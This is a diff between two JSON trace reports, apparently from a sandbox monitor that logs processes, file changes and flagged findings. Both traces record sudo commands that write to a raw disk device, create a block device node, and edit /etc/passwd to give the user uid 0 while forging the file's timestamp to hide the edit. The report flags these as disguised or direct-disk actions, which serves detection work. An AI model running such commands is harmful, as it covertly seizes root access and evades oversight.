@@ -10,11 +10,11 @@
  },
  "environment": {
   "arch": "aarch64",
-  "image": "debian-13.7-f690ed220a14dcec",
+  "image": "unpipe-arm64-bd30c7e35037261b",
   "user": "user"
  },
  "run": {
-  "durationMs": 293,
+  "durationMs": 526,
   "exitCode": 0,
   "timedOut": false,
   "leftovers": [],
@@ -25,8 +25,8 @@
  },
  "processes": [
   {
-   "pid": 250,
-   "ppid": 249,
+   "pid": 247,
+   "ppid": 246,
    "exe": "/usr/bin/dash",
    "execs": [
     {
@@ -41,8 +41,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 252,
-   "ppid": 251,
+   "pid": 249,
+   "ppid": 248,
    "exe": "/usr/bin/ls",
    "execs": [
     {
@@ -56,8 +56,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 253,
-   "ppid": 251,
+   "pid": 250,
+   "ppid": 248,
    "exe": "/usr/bin/grep",
    "execs": [
     {
@@ -75,8 +75,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 254,
-   "ppid": 251,
+   "pid": 251,
+   "ppid": 248,
    "exe": "/usr/bin/head",
    "execs": [
     {
@@ -90,8 +90,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 255,
-   "ppid": 250,
+   "pid": 252,
+   "ppid": 247,
    "exe": "/usr/bin/sudo",
    "execs": [
     {
@@ -105,6 +105,61 @@
       "count=0",
       "conv=notrunc",
       "status=none"
+     ]
+    }
+   ],
+   "exit": "exit 0"
+  },
+  {
+   "pid": 253,
+   "ppid": 252,
+   "exe": "/usr/sbin/unix_chkpwd",
+   "execs": [
+    {
+     "exe": "/usr/sbin/unix_chkpwd",
+     "argv": [
+      "/usr/sbin/unix_chkpwd",
+      "user",
+      "chkexpiry"
+     ]
+    }
+   ],
+   "exit": "exit 0"
+  },
+  {
+   "pid": 254,
+   "ppid": 252,
+   "exe": "/usr/bin/dd",
+   "execs": [
+    {
+     "exe": "/usr/bin/dd",
+     "argv": [
+      "dd",
+      "if=/dev/null",
+      "of=/dev/wda",
+      "bs=1",
+      "count=0",
+      "conv=notrunc",
+      "status=none"
+     ]
+    }
+   ],
+   "exit": "exit 0"
+  },
+  {
+   "pid": 255,
+   "ppid": 247,
+   "exe": "/usr/bin/sudo",
+   "execs": [
+    {
+     "exe": "/usr/bin/sudo",
+     "argv": [
+      "sudo",
+      "mknod",
+      "/tmp/unpipe-disk",
+      "b",
+      "254",
+      "0"
      ]
     }
    ],
@@ -129,18 +184,16 @@
   {
    "pid": 257,
    "ppid": 255,
-   "exe": "/usr/bin/dd",
+   "exe": "/usr/bin/mknod",
    "execs": [
     {
-     "exe": "/usr/bin/dd",
+     "exe": "/usr/bin/mknod",
      "argv": [
-      "dd",
-      "if=/dev/null",
-      "of=/dev/wda",
-      "bs=1",
-      "count=0",
-      "conv=notrunc",
-      "status=none"
+      "mknod",
+      "/tmp/unpipe-disk",
+      "b",
+      "254",
+      "0"
      ]
     }
    ],
@@ -148,18 +201,16 @@
   },
   {
    "pid": 258,
-   "ppid": 250,
+   "ppid": 247,
    "exe": "/usr/bin/sudo",
    "execs": [
     {
      "exe": "/usr/bin/sudo",
      "argv": [
       "sudo",
-      "mknod",
-      "/tmp/unpipe-disk",
-      "b",
-      "254",
-      "0"
+      "sh",
+      "-c",
+      "t=$(stat -c %y /etc/passwd) && sed -i \"s/^user:x:1000:/user:x:0000:/\" /etc/passwd && touch -d \"$t\" /etc/passwd"
      ]
     }
    ],
@@ -184,57 +235,6 @@
   {
    "pid": 260,
    "ppid": 258,
-   "exe": "/usr/bin/mknod",
-   "execs": [
-    {
-     "exe": "/usr/bin/mknod",
-     "argv": [
-      "mknod",
-      "/tmp/unpipe-disk",
-      "b",
-      "254",
-      "0"
-     ]
-    }
-   ],
-   "exit": "exit 0"
-  },
-  {
-   "pid": 261,
-   "ppid": 250,
-   "exe": "/usr/bin/sudo",
-   "execs": [
-    {
-     "exe": "/usr/bin/sudo",
-     "argv": [
-      "sudo",
-      "sh",
-      "-c",
-      "t=$(stat -c %y /etc/passwd) && sed -i \"s/^user:x:1000:/user:x:0000:/\" /etc/passwd && touch -d \"$t\" /etc/passwd"
-     ]
-    }
-   ],
-   "exit": "exit 0"
-  },
-  {
-   "pid": 262,
-   "ppid": 261,
-   "exe": "/usr/sbin/unix_chkpwd",
-   "execs": [
-    {
-     "exe": "/usr/sbin/unix_chkpwd",
-     "argv": [
-      "/usr/sbin/unix_chkpwd",
-      "user",
-      "chkexpiry"
-     ]
-    }
-   ],
-   "exit": "exit 0"
-  },
-  {
-   "pid": 263,
-   "ppid": 261,
    "exe": "/usr/bin/dash",
    "execs": [
     {
@@ -249,8 +249,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 264,
-   "ppid": 263,
+   "pid": 261,
+   "ppid": 260,
    "exe": "/usr/bin/stat",
    "execs": [
     {
@@ -266,8 +266,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 265,
-   "ppid": 263,
+   "pid": 262,
+   "ppid": 260,
    "exe": "/usr/bin/sed",
    "execs": [
     {
@@ -283,8 +283,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 266,
-   "ppid": 263,
+   "pid": 263,
+   "ppid": 260,
    "exe": "/usr/bin/touch",
    "execs": [
     {
@@ -292,7 +292,7 @@
      "argv": [
       "touch",
       "-d",
-      "2026-12-19 17:08:22.662025180 +0000",
+      "1980-01-01 00:00:00.000000000 +0000",
       "/etc/passwd"
      ]
     }
@@ -303,17 +303,6 @@
  "files": {
   "created": [
    {
-    "path": "/home/user/.sudo_as_admin_successful",
-    "content": true,
-    "trusted": true,
-    "type": "f",
-    "mode": "644",
-    "size": 0,
-    "uid": 1000,
-    "sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
-    "by": "sudo (pid 255)"
-   },
-   {
     "path": "/tmp/unpipe-disk",
     "content": true,
     "trusted": true,
@@ -321,7 +310,7 @@
     "mode": "644",
     "size": 0,
     "uid": 0,
-    "by": "mknod (pid 260)"
+    "by": "mknod (pid 257)"
    }
   ],
   "modified": [
@@ -335,25 +324,7 @@
     "uid": 0,
     "sha256": "f987f1a1e3d1bfc223ef545d549df84ab578cb24e3334b901d2f45750c766ba6",
     "disguised": true,
-    "by": "touch (pid 266)"
-   },
-   {
-    "path": "/home",
-    "content": false,
-    "trusted": true,
-    "type": "d",
-    "mode": "755",
-    "size": 4096,
-    "uid": 0
-   },
-   {
-    "path": "/home/user",
-    "content": false,
-    "trusted": true,
-    "type": "d",
-    "mode": "700",
-    "size": 4096,
-    "uid": 1000
+    "by": "touch (pid 263)"
    }
   ],
   "deleted": [],
@@ -385,8 +356,8 @@
    "explain": "Writing a disk device changes data under the file system, where the file diff cannot see it. Making a device node is a way to reach a disk directly.",
    "evidence": [
     {
-     "text": "mknod block device /tmp/unpipe-disk ← mknod (pid 260)",
-     "pid": 260
+     "text": "mknod block device /tmp/unpipe-disk ← mknod (pid 257)",
+     "pid": 257
     }
    ]
   },
@@ -412,15 +383,15 @@
    "evidence": [
     {
      "text": "sudo dd if=/dev/null of=/dev/wda bs=1 count=0 conv=notrunc status=none",
-     "pid": 255
+     "pid": 252
     },
     {
      "text": "sudo mknod /tmp/unpipe-disk b 254 0",
-     "pid": 258
+     "pid": 255
     },
     {
      "text": "sudo sh -c t=$(stat -c %y /etc/passwd) && sed -i \"s/^user:x:1000:/user:x:0000:/\" /etc/passwd && touch -d \"$t\" /etc/passwd",
-     "pid": 261
+     "pid": 258
     }
    ]
   }
